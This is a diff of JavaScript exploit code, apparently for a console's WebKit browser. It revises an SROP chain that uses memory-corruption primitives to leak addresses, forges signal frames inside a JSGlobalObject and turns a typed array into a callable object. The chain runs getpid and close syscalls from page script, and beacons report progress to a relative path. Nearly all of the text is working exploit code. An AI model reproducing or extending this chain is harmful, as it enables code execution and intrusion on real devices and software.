@@ -5,7 +5,7 @@
 function bs(t){try{navigator.sendBeacon('/beacon/T14V-'+encodeURIComponent(t),'');}catch(e){}}
 function bh(t,v){bs(t+'='+hex(v));}
 bs('BOOT');
-if(localStorage.getItem('v314cf')){localStorage.removeItem('v314cf');bs('POSTFIRE');throw 0;}
+if(localStorage.getItem('v317f')){localStorage.removeItem('v317f');bs('POSTFIRE');throw 0;}
 /* bs('Q10STUB'); */
 var K=512,PF=150,SZ=192,fired=false,faces=null,AT=0;
 
@@ -323,7 +323,12 @@ function phase(){
           function rdr(a,l){wr6(d2+0x10,a);h0[d2+0x18]=l&0xFF;h0[d2+0x19]=(l>>8)&0xFF;h0[d2+0x1A]=0;h0[d2+0x1B]=0;}
           function rdV(o){var v=0;for(var i=0;i<6;i++)v+=varr[o+i]*Math.pow(256,i);return v;}
           function X(){for(var i=0;i<6;i++)h0[d2+0x10+i]=omv[i];h0[d2+0x18]=oml&0xFF;h0[d2+0x19]=(oml>>8)&0xFF;h0[d2+0x1A]=(oml>>16)&0xFF;h0[d2+0x1B]=(oml>>24)&0xFF;}
-          // v314c: SROP diagnostic — 3s nanosleep + pre-captured sendBeacon
+          // v317: SROP CHAIN — getpid → sigreturn → close(998)
+          // Frame1 at JSGlobalObject+0x00: getpid(20), mc_rdi=&Frame2, mc_rsp=vmv (→SR)
+          // Frame2 at JSGlobalObject+0x100: close(998), mc_rsp=vmv+0x80 (crash zone)
+          // vmv+0x00: sigreturn stub address (ret target from Frame1)
+          // After getpid: ret pops [vmv]=SR → sigreturn(rdi=&Frame2) → close(998) → crash
+          // If GO→crash: 3-syscall chain (getpid+sigreturn+close) from one trigger
           rdr(0x10004FDB70,8);var bfly=rdV(0);X();
           rdr(bfly-16,8);var p1=rdV(0);X();
           rdr(p1,8);
@@ -334,33 +339,55 @@ function phase(){
           var t0=varr[0],t1=varr[1],t2=varr[2],t3=varr[3],t4=varr[4],t5=varr[5];
           X();
           var T=t0+t1*256+t2*65536+t3*16777216+t4*4294967296+t5*1099511627776;
+          var SR=T+0x19B0;
+          var JSG=0x10004fdb68;
+          var F2=JSG+0x100;
           bs('PRE');
           var sB=navigator.sendBeacon.bind(navigator);
           var wv=function(off,val){for(var i=0;i<6;i++){varr[off+i]=val%256;val=(val-val%256)/256;}varr[off+6]=0;varr[off+7]=0;};
-          varr[0]=3;for(var i=1;i<16;i++)varr[i]=0;
+          // Step 1: write SR address at vmv+0x00 (through varr, still pointing at vmv)
+          wv(0x00,SR);
           bs('FRM');
-          rdr(0x10004fdb68,240);
-          wv(0x08,0);
-          wv(0x10,0);
-          wv(0x18,vmv);
-          wv(0x20,0);
-          wv(0x48,240);
+          // Step 2: write Frame1 at JSGlobalObject
+          rdr(JSG,240);
+          wv(0x08,0);wv(0x10,0);
+          wv(0x18,F2);            // mc_rdi = &Frame2 (passed to sigreturn as ucontext*)
+          wv(0x20,0);wv(0x28,0);
+          wv(0x48,20);            // mc_rax = getpid NR
           wv(0xA0,0);
-          wv(0xB0,T+9);
-          wv(0xB8,0x33);
-          wv(0xC0,0x202);
-          wv(0xC8,vmv+0x80);
-          wv(0xD0,0x2B);
-          wv(0xD8,0x320);
-          wv(0xE0,0x10000);
+          wv(0xB0,T+9);          // mc_rip = syscall insn
+          wv(0xB8,0x43);         // mc_cs = Orbis
+          wv(0xC0,0x202);        // mc_rflags = IF
+          wv(0xC8,vmv);          // mc_rsp = vmv (contains SR at +0x00)
+          wv(0xD0,0x3B);         // mc_ss = Orbis
+          wv(0xD8,0x480);        // mc_len = Orbis
+          wv(0xE0,0x10002);      // mc_fpformat = Orbis
+          X();
+          try{sB('/beacon/T14V-F1','');}catch(e){}
+          // Step 3: write Frame2 at JSGlobalObject+0x100
+          rdr(F2,240);
+          wv(0x08,0);wv(0x10,0);
+          wv(0x18,998);           // mc_rdi = 998 (bad fd for close)
+          wv(0x20,0);wv(0x28,0);
+          wv(0x48,6);             // mc_rax = close NR
+          wv(0xA0,0);
+          wv(0xB0,T+9);          // mc_rip = syscall insn
+          wv(0xB8,0x43);         // mc_cs = Orbis
+          wv(0xC0,0x202);        // mc_rflags = IF
+          wv(0xC8,vmv+0x80);     // mc_rsp = crash zone
+          wv(0xD0,0x3B);         // mc_ss = Orbis
+          wv(0xD8,0x480);        // mc_len = Orbis
+          wv(0xE0,0x10002);      // mc_fpformat = Orbis
           X();
           try{sB('/beacon/T14V-WR','');}catch(e){}
+          // Step 4: morph varr to InternalFunction → sigreturn(JSGlobalObject=Frame1)
           h0[d2]=c0;h0[d2+1]=c1;h0[d2+2]=c2;h0[d2+3]=c3;h0[d2+4]=c4;h0[d2+5]=c5;h0[d2+6]=c6;h0[d2+7]=c7;
-          var SR=T+0x19B0;
           wr6(d2+0x10,SR);h0[d2+0x16]=0;h0[d2+0x17]=0;
           wr6(d2+0x18,SR+8);h0[d2+0x1E]=0;h0[d2+0x1F]=0;
-          wr6(d2+0x28,0x10004fdb68);h0[d2+0x2E]=0;h0[d2+0x2F]=0;
+          wr6(d2+0x28,JSG);h0[d2+0x2E]=0;h0[d2+0x2F]=0;
           try{sB('/beacon/T14V-GO','');}catch(e){}
+          // Fire: sigreturn(Frame1) → getpid → ret → SR → sigreturn(Frame2) → close(998) → crash
+          localStorage.setItem('v317f','1');
           varr();
           try{sB('/beacon/T14V-RET','');}catch(e){}
           bs('DONE');
